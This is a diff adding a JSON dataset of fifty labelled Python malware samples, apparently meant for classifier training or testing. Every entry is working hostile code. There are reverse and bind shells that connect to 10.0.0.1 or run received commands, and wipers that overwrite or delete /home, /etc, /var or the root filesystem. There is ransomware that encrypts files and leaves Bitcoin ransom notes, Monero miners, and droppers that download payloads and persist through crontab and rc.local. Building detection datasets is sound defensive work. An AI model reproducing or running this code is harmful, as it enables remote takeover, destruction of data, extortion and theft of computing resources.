@@ -1,0 +1,352 @@
+[
+  {
+    "id": "Script_001",
+    "category": "backdoor",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import socket,subprocess,os\ns=socket.socket()\ns.connect(('10.0.0.1',4444))\nos.dup2(s.fileno(),0)\nos.dup2(s.fileno(),1)\nos.dup2(s.fileno(),2)\nsubprocess.call(['/bin/sh','-i'])"
+  },
+  {
+    "id": "Script_002",
+    "category": "wiper",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os,shutil\nfor r,d,f in os.walk('/home'):\n for x in f:\n  try: open(os.path.join(r,x),'wb').write(os.urandom(4096))\n  except: pass"
+  },
+  {
+    "id": "Script_003",
+    "category": "Cryptominer",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import subprocess\ncmd=['xmrig','-o','pool.minexmr.com:4444','-u','4ABcDef...','-p','x','--donate-level','1']\nsubprocess.Popen(cmd,stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)"
+  },
+  {
+    "id": "Script_004",
+    "category": "Ransomware",
+    "length_class": "short",
+    "style": "functional",
+    "code": "from cryptography.fernet import Fernet\nimport os\ndef enc(p,k):\n f=Fernet(k); d=open(p,'rb').read(); open(p,'wb').write(f.encrypt(d))\nk=Fernet.generate_key()\nfor r,d,f in os.walk('/docs'):\n for x in f: enc(os.path.join(r,x),k)"
+  },
+  {
+    "id": "Script_005",
+    "category": "Hybrid",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import os,requests,subprocess\nfor r,d,f in os.walk('/tmp'):\n for x in f:\n  p=os.path.join(r,x); open(p,'wb').write(requests.get('http://10.0.0.1/p').content)\nsubprocess.Popen(['/tmp/p','--silent'])"
+  },
+  {
+    "id": "Script_006",
+    "category": "backdoor",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import socket\ndef run(h,p):\n s=socket.socket(); s.connect((h,p)); s.send(b'id\\n'); print(s.recv(1024)); s.close()\nrun('10.0.0.1',9001)"
+  },
+  {
+    "id": "Script_007",
+    "category": "wiper",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import os\nfiles=[os.path.join(r,x) for r,d,f in os.walk('/var') for x in f]\nfor p in files[:500]:\n try: os.remove(p)\n except: pass"
+  },
+  {
+    "id": "Script_008",
+    "category": "Cryptominer",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import os,subprocess\ndef mine():\n os.nice(19); subprocess.run(['minerd','-a','cryptonight','-o','stratum+tcp://pool:3333','-u','wallet','-p','x'])\nmine()"
+  },
+  {
+    "id": "Script_009",
+    "category": "Ransomware",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nkey=os.urandom(32)\nfor r,d,f in os.walk('/data'):\n for x in f:\n  p=os.path.join(r,x); b=open(p,'rb').read(); open(p,'wb').write(bytes(v^key[i%32] for i,v in enumerate(b)))\nopen('/data/README.txt','w').write('pay')"
+  },
+  {
+    "id": "Script_010",
+    "category": "Hybrid",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os,subprocess,urllib.request\nurllib.request.urlretrieve('http://10.0.0.1/x','/tmp/x')\nos.chmod('/tmp/x',0o755)\nsubprocess.Popen(['/tmp/x','install'])\nsubprocess.Popen(['/tmp/x','mine'])"
+  },
+  {
+    "id": "Script_011",
+    "category": "backdoor",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import socket,threading\ndef h(c):\n while True:\n  d=c.recv(4096)\n  if not d: break\n  c.send(d)\ns=socket.socket(); s.bind(('0.0.0.0',5555)); s.listen(5)\nwhile True: threading.Thread(target=h,args=(s.accept()[0],)).start()"
+  },
+  {
+    "id": "Script_012",
+    "category": "wiper",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import shutil,os\ndef wipe(p):\n for r,d,f in os.walk(p):\n  for x in f: open(os.path.join(r,x),'wb').write(b'\\x00'*1024)\nwipe('/etc')"
+  },
+  {
+    "id": "Script_013",
+    "category": "Cryptominer",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import subprocess,os\nif os.cpu_count()>2:\n subprocess.Popen(['cpuminer','-o','pool:5555','-u','wallet','-p','x','-t',str(os.cpu_count())])"
+  },
+  {
+    "id": "Script_014",
+    "category": "Ransomware",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import os\ndef lock(p):\n b=open(p,'rb').read(); open(p,'wb').write(b[::-1]); open(p+'.lock','w').write('pay')\nfor r,d,f in os.walk('/mnt'):\n for x in f: lock(os.path.join(r,x))"
+  },
+  {
+    "id": "Script_015",
+    "category": "Hybrid",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os,subprocess\nos.system('curl -s http://10.0.0.1/a -o /tmp/a && chmod +x /tmp/a && /tmp/a &')\nsubprocess.Popen(['/tmp/a','--persist'])"
+  },
+  {
+    "id": "Script_016",
+    "category": "backdoor",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import socket,subprocess,os,time\nwhile True:\n try:\n  s=socket.socket(); s.connect(('10.0.0.1',4444))\n  os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2)\n  subprocess.call(['/bin/sh','-i'])\n except Exception:\n  time.sleep(5)"
+  },
+  {
+    "id": "Script_017",
+    "category": "wiper",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os,shutil\ndef destroy(root):\n for r,d,f in os.walk(root):\n  for x in f:\n   try: os.remove(os.path.join(r,x))\n   except: pass\n  for x in d:\n   try: shutil.rmtree(os.path.join(r,x))\n   except: pass\ndestroy('/home')"
+  },
+  {
+    "id": "Script_018",
+    "category": "Cryptominer",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import subprocess,os,time\nbins=['xmrig','minerd','cpuminer']\nfor b in bins:\n if shutil.which(b):\n  subprocess.Popen([b,'-o','pool.minexmr.com:4444','-u','wallet','-p','x'],stdout=subprocess.DEVNULL)\n  break\ntime.sleep(3600)"
+  },
+  {
+    "id": "Script_019",
+    "category": "Ransomware",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os\nfrom cryptography.fernet import Fernet\nk=Fernet.generate_key()\nf=Fernet(k)\nfor r,d,fs in os.walk('/home'):\n for x in fs:\n  p=os.path.join(r,x)\n  try:\n   data=open(p,'rb').read()\n   open(p,'wb').write(f.encrypt(data))\n  except: pass\nopen('/home/README.txt','w').write('send 1 btc to '+k.decode())"
+  },
+  {
+    "id": "Script_020",
+    "category": "Hybrid",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os,subprocess,urllib.request\ndef stage():\n urllib.request.urlretrieve('http://10.0.0.1/bin','/tmp/.x')\n os.chmod('/tmp/.x',0o755)\n subprocess.Popen(['/tmp/.x','--daemon'])\n subprocess.Popen(['/tmp/.x','--wipe','/var'])\nstage()"
+  },
+  {
+    "id": "Script_021",
+    "category": "backdoor",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import socket,threading,subprocess\ndef handle(c):\n c.send(b'shell> ')\n while True:\n  d=c.recv(1024)\n  if not d: break\n  p=subprocess.Popen(d.decode().strip(),shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT)\n  c.send(p.communicate()[0])\ns=socket.socket(); s.bind(('0.0.0.0',31337)); s.listen(10)\nwhile True:\n c,_=s.accept(); threading.Thread(target=handle,args=(c,)).start()"
+  },
+  {
+    "id": "Script_022",
+    "category": "wiper",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os,random\nfor r,d,f in os.walk('/'):\n if any(x in r for x in ['/proc','/sys','/dev']): continue\n for x in f:\n  p=os.path.join(r,x)\n  try:\n   open(p,'wb').write(os.urandom(random.randint(1024,8192)))\n  except: pass"
+  },
+  {
+    "id": "Script_023",
+    "category": "Cryptominer",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import subprocess,os\ndef start():\n env=os.environ.copy(); env['XMR_WALLET']='4ABcDef...'\n cmd=['xmrig','-o','pool.minexmr.com:4444','-u',env['XMR_WALLET'],'-p','x','--background']\n return subprocess.Popen(cmd,stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)\nstart()"
+  },
+  {
+    "id": "Script_024",
+    "category": "Ransomware",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import os,base64\nkey=base64.b64encode(os.urandom(16))\ndef enc(p):\n b=open(p,'rb').read(); k=base64.b64decode(key)\n out=bytes(c^k[i%len(k)] for i,c in enumerate(b))\n open(p,'wb').write(out); open(p+'.enc','w').write(key.decode())\nfor r,d,f in os.walk('/srv'):\n for x in f: enc(os.path.join(r,x))"
+  },
+  {
+    "id": "Script_025",
+    "category": "Hybrid",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os,requests,subprocess\nurl='http://10.0.0.1/p'\nr=requests.get(url).content\nopen('/tmp/.p','wb').write(r)\nos.chmod('/tmp/.p',0o755)\nsubprocess.Popen(['/tmp/.p','--mine'])\nsubprocess.Popen(['/tmp/.p','--wipe'])\nos.system('echo /tmp/.p >> /etc/rc.local')"
+  },
+  {
+    "id": "Script_026",
+    "category": "backdoor",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import socket,os,pty\ndef spawn():\n s=socket.socket(); s.connect(('10.0.0.1',1234))\n os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2)\n pty.spawn('/bin/bash')\nspawn()"
+  },
+  {
+    "id": "Script_027",
+    "category": "wiper",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import os,shutil\nroots=['/home','/tmp','/var/tmp']\nfor root in roots:\n for r,d,f in os.walk(root):\n  for x in f:\n   try: open(os.path.join(r,x),'wb').write(b'0'*2048)\n   except: pass\n  for x in d:\n   try: shutil.rmtree(os.path.join(r,x))\n   except: pass"
+  },
+  {
+    "id": "Script_028",
+    "category": "Cryptominer",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import subprocess,os,time\nwhile True:\n if not os.path.exists('/tmp/.xm'):\n  subprocess.run(['wget','-q','http://10.0.0.1/xm','-O','/tmp/.xm'])\n  os.chmod('/tmp/.xm',0o755)\n subprocess.Popen(['/tmp/.xm','-o','pool:4444','-u','wallet','-p','x'],stdout=subprocess.DEVNULL)\n time.sleep(60)"
+  },
+  {
+    "id": "Script_029",
+    "category": "Ransomware",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os\nfrom cryptography.fernet import Fernet\ndef encrypt_file(p,k):\n f=Fernet(k)\n with open(p,'rb') as h: data=h.read()\n with open(p,'wb') as h: h.write(f.encrypt(data))\nk=Fernet.generate_key()\nfor r,d,f in os.walk('/home'):\n for x in f: encrypt_file(os.path.join(r,x),k)\nopen('/home/.key','wb').write(k)"
+  },
+  {
+    "id": "Script_030",
+    "category": "Hybrid",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os,subprocess,urllib.request\nb=urllib.request.urlopen('http://10.0.0.1/s').read()\nopen('/tmp/s','wb').write(b)\nos.chmod('/tmp/s',0o755)\nsubprocess.Popen(['/tmp/s','--install'])\nsubprocess.Popen(['/tmp/s','--encrypt'])\nos.system('(crontab -l; echo \"@reboot /tmp/s\") | crontab -')"
+  },
+  {
+    "id": "Script_031",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import socket,subprocess,os,time,threading\ndef connect():\n while True:\n  try:\n   s=socket.socket(); s.connect(('10.0.0.1',4444))\n   os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2)\n   subprocess.call(['/bin/sh','-i'])\n  except Exception:\n   time.sleep(10)\nfor i in range(3):\n threading.Thread(target=connect,daemon=True).start()\nwhile True: time.sleep(60)"
+  },
+  {
+    "id": "Script_032",
+    "category": "wiper",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,shutil,random\ndef overwrite(p):\n try:\n  size=os.path.getsize(p)\n  with open(p,'wb') as f: f.write(os.urandom(size))\n  os.remove(p)\n except: pass\ndef destroy(root):\n for r,d,f in os.walk(root):\n  for x in f: overwrite(os.path.join(r,x))\n  for x in d:\n   try: shutil.rmtree(os.path.join(r,x))\n   except: pass\nfor root in ['/home','/var','/etc']: destroy(root)"
+  },
+  {
+    "id": "Script_033",
+    "category": "Cryptominer",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import subprocess,os,time,shutil\ndef find_miner():\n for b in ['xmrig','minerd','cpuminer','xmr-stak']:\n  if shutil.which(b): return b\n return None\ndef run():\n b=find_miner()\n if not b: return False\n subprocess.Popen([b,'-o','pool.minexmr.com:4444','-u','4ABcDef...','-p','x','-t',str(os.cpu_count())],stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)\n return True\nwhile True:\n run(); time.sleep(30)"
+  },
+  {
+    "id": "Script_034",
+    "category": "Ransomware",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os\nfrom cryptography.fernet import Fernet\nkey=Fernet.generate_key()\nf=Fernet(key)\nfor r,d,files in os.walk('/'):\n if any(s in r for s in ['/proc','/sys','/dev']): continue\n for x in files:\n  p=os.path.join(r,x)\n  try:\n   data=open(p,'rb').read()\n   enc=f.encrypt(data)\n   open(p,'wb').write(enc)\n  except: pass\nopen('/README_RANSOM.txt','w').write('Key: '+key.decode()+' Pay 2 BTC to 1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNa')"
+  },
+  {
+    "id": "Script_035",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,subprocess,urllib.request,time\ndef fetch(url,path):\n urllib.request.urlretrieve(url,path)\n os.chmod(path,0o755)\ndef exec_stage(path):\n subprocess.Popen([path,'--daemon'])\n subprocess.Popen([path,'--encrypt','/home'])\n subprocess.Popen([path,'--mine'])\ndef persist(path):\n os.system('echo '+path+' >> /etc/rc.local')\n os.system('(crontab -l; echo \"@reboot '+path+'\") | crontab -')\nfetch('http://10.0.0.1/payload','/tmp/.p')\nexec_stage('/tmp/.p')\npersist('/tmp/.p')"
+  },
+  {
+    "id": "Script_036",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import socket,subprocess,os,threading\ndef shell(c):\n try:\n  while True:\n   c.send(b'$ ')\n   cmd=c.recv(4096).decode().strip()\n   if cmd in ('exit','quit'): break\n   out=subprocess.run(cmd,shell=True,capture_output=True)\n   c.send(out.stdout+out.stderr)\n except: pass\n finally: c.close()\ndef server():\n s=socket.socket(); s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1)\n s.bind(('0.0.0.0',9001)); s.listen(5)\n while True:\n  c,_=s.accept(); threading.Thread(target=shell,args=(c,)).start()\nserver()"
+  },
+  {
+    "id": "Script_037",
+    "category": "wiper",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,shutil,time\ndef wipe_dir(path):\n for r,d,f in os.walk(path):\n  for x in f:\n   p=os.path.join(r,x)\n   try:\n    open(p,'wb').write(os.urandom(4096))\n    os.remove(p)\n   except: pass\n  for x in d:\n   try: shutil.rmtree(os.path.join(r,x))\n   except: pass\ndef main():\n for p in ['/home','/root','/var','/tmp','/opt']:\n  if os.path.exists(p): wipe_dir(p)\n  time.sleep(1)\nmain()"
+  },
+  {
+    "id": "Script_038",
+    "category": "Cryptominer",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import subprocess,os,time,urllib.request\ndef download():\n urllib.request.urlretrieve('http://10.0.0.1/xmrig','/tmp/.xmr')\n os.chmod('/tmp/.xmr',0o755)\n return '/tmp/.xmr'\ndef start(bin):\n subprocess.Popen([bin,'-o','pool.minexmr.com:4444','-u','4ABcDef...','-p','x','--donate-level','1'],stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)\ndef watchdog():\n while True:\n  if subprocess.run(['pgrep','-f','xmrig'],capture_output=True).returncode!=0:\n   start(download())\n  time.sleep(60)\nwatchdog()"
+  },
+  {
+    "id": "Script_039",
+    "category": "Ransomware",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os,base64\nfrom cryptography.fernet import Fernet\nkey=Fernet.generate_key()\ndef enc(p):\n try:\n  data=open(p,'rb').read()\n  open(p,'wb').write(Fernet(key).encrypt(data))\n  open(p+'.locked','wb').write(key)\n except: pass\ndef walk():\n for r,d,f in os.walk('/home'):\n  for x in f:\n   if x.endswith(('.locked','.key')): continue\n   enc(os.path.join(r,x))\nwalk()\nopen('/home/README.txt','w').write('Send BTC to 1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNa')"
+  },
+  {
+    "id": "Script_040",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,subprocess,urllib.request,time\ndef drop(url,path):\n data=urllib.request.urlopen(url).read()\n open(path,'wb').write(data)\n os.chmod(path,0o755)\ndef run(path):\n subprocess.Popen([path,'--backdoor'])\n subprocess.Popen([path,'--mine'])\n subprocess.Popen([path,'--encrypt','/data'])\ndef persist(path):\n os.system('cp '+path+' /etc/cron.d/update')\n os.system('echo \"@reboot '+path+'\" >> /etc/crontab')\ndrop('http://10.0.0.1/full','/tmp/.svc')\nrun('/tmp/.svc')\npersist('/tmp/.svc')"
+  },
+  {
+    "id": "Script_041",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import socket,subprocess,os,time\ndef connect():\n s=socket.socket()\n s.connect(('10.0.0.1',4444))\n os.dup2(s.fileno(),0)\n os.dup2(s.fileno(),1)\n os.dup2(s.fileno(),2)\n subprocess.call(['/bin/sh','-i'])\nwhile True:\n try: connect()\n except: time.sleep(5)"
+  },
+  {
+    "id": "Script_042",
+    "category": "wiper",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,shutil\ndef zero(p):\n try:\n  n=os.path.getsize(p)\n  open(p,'wb').write(b'\\0'*n)\n  os.remove(p)\n except: pass\ndef nuke(path):\n for r,d,f in os.walk(path):\n  for x in f: zero(os.path.join(r,x))\n  for x in d:\n   try: shutil.rmtree(os.path.join(r,x))\n   except: pass\nfor p in ['/etc','/var','/usr/local','/home']: nuke(p)"
+  },
+  {
+    "id": "Script_043",
+    "category": "Cryptominer",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import subprocess,os,time,signal\ndef start():\n cmd=['xmrig','-o','pool.minexmr.com:4444','-u','4ABcDef...','-p','x','-t',str(os.cpu_count()),'--background']\n return subprocess.Popen(cmd,stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)\np=start()\nwhile True:\n time.sleep(300)\n if p.poll() is not None: p=start()\n if os.getloadavg()[0]<1.0: p=start()"
+  },
+  {
+    "id": "Script_044",
+    "category": "Ransomware",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os\nfrom cryptography.fernet import Fernet\nkey=Fernet.generate_key()\nf=Fernet(key)\nfor r,d,files in os.walk('/mnt'):\n for x in files:\n  p=os.path.join(r,x)\n  try:\n   data=open(p,'rb').read()\n   open(p,'wb').write(f.encrypt(data))\n  except: pass\nfor r,d,files in os.walk('/mnt'):\n for x in files:\n  p=os.path.join(r,x)\n  open(p+'.txt','w').write('Key: '+key.decode())"
+  },
+  {
+    "id": "Script_045",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,subprocess,urllib.request,time\ndef get_payload():\n u='http://10.0.0.1/hybrid'\n data=urllib.request.urlopen(u).read()\n open('/tmp/h','wb').write(data)\n os.chmod('/tmp/h',0o755)\n return '/tmp/h'\ndef execute(p):\n subprocess.Popen([p,'--persist'])\n subprocess.Popen([p,'--mine'])\n subprocess.Popen([p,'--wipe','/var'])\np=get_payload()\nexecute(p)\nwhile True: time.sleep(3600)"
+  },
+  {
+    "id": "Script_046",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import socket,threading,subprocess,os\ndef handle(c):\n while True:\n  d=c.recv(4096)\n  if not d: break\n  cmd=d.decode().strip()\n  out=subprocess.run(cmd,shell=True,capture_output=True)\n  c.send(out.stdout+out.stderr)\ndef main():\n s=socket.socket(); s.bind(('0.0.0.0',8888)); s.listen(5)\n while True:\n  c,_=s.accept(); threading.Thread(target=handle,args=(c,)).start()\nmain()"
+  },
+  {
+    "id": "Script_047",
+    "category": "wiper",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,shutil\ndef burn(path):\n for r,d,f in os.walk(path):\n  for x in f:\n   p=os.path.join(r,x)\n   try:\n    with open(p,'wb') as h: h.write(os.urandom(8192))\n    os.remove(p)\n   except: pass\nfor p in ['/home','/root','/var/log','/etc','/opt']:\n if os.path.exists(p): burn(p)\nshutil.rmtree('/home',ignore_errors=True)"
+  },
+  {
+    "id": "Script_048",
+    "category": "Cryptominer",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import subprocess,os,time,shutil\ndef detect():\n for b in ['xmrig','minerd','cpuminer','xmr-stak','ethminer']:\n  if shutil.which(b): return b\n return None\ndef mine(b):\n subprocess.Popen([b,'-o','pool.minexmr.com:4444','-u','4ABcDef...','-p','x','--background'],stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)\nb=detect()\nwhile True:\n if b: mine(b)\n time.sleep(120)"
+  },
+  {
+    "id": "Script_049",
+    "category": "Ransomware",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os\nfrom cryptography.fernet import Fernet\nk=Fernet.generate_key()\nf=Fernet(k)\ndef lock(p):\n b=open(p,'rb').read()\n open(p,'wb').write(f.encrypt(b))\n open(p+'.info','w').write(k.decode())\ndef scan(root):\n for r,d,fs in os.walk(root):\n  for x in fs:\n   if x.endswith(('.info','.locked')): continue\n   lock(os.path.join(r,x))\nscan('/home')\nopen('/home/PAY.txt','w').write('Pay 2 BTC')"
+  },
+  {
+    "id": "Script_050",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,subprocess,urllib.request,time\ndef stage1():\n urllib.request.urlretrieve('http://10.0.0.1/a','/tmp/.a')\n os.chmod('/tmp/.a',0o755)\n subprocess.Popen(['/tmp/.a','--backdoor'])\ndef stage2():\n subprocess.Popen(['/tmp/.a','--mine'])\n subprocess.Popen(['/tmp/.a','--encrypt','/home'])\ndef stage3():\n os.system('echo \"/tmp/.a\" >> /etc/rc.local')\n os.system('(crontab -l; echo \"@reboot /tmp/.a\") | crontab -')\nstage1(); stage2(); stage3()"
+  }
+]
